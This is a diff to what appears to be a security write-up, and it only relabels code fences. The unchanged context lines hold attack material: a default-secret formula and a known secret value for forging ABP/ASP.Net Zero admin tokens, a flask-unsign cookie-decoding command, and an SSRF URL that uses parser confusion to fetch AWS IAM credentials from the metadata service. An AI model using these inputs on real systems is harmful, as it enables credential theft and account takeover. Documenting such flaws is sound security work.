@@ -44,7 +44,7 @@ never randomised. Same pattern applies to commercial ASP.Net Zero framework.
 
 **Secret formula:**
 
-```
+```text
 # ABP (open-source)
 <ProjectName>_C421AAEE0D114E9C
 
@@ -354,7 +354,7 @@ making user #1 (admin) reliable forgery target.
 
 **Known default secret value:**
 
-```
+```text
 c292a0a3aa32397cdb050e233733900f
 ```
 
@@ -387,7 +387,7 @@ HTTP request is made with `requests`, which parses URLs differently. Specially
 crafted URL passes hostname check while causing `requests` to connect to
 internal/metadata address:
 
-```
+```text
 http://169.254.169.254\@8.8.8.8/latest/meta-data/iam/security-credentials/
 ```
 
@@ -447,7 +447,7 @@ flask-unsign --unsign --cookie "<session-cookie>" --no-literal-eval
 
 **SSRF to AWS metadata service via URL parser confusion:**
 
-```
+```text
 # Add as a URL data source in the admin UI
 http://169.254.169.254\@8.8.8.8/latest/meta-data/iam/security-credentials/
 
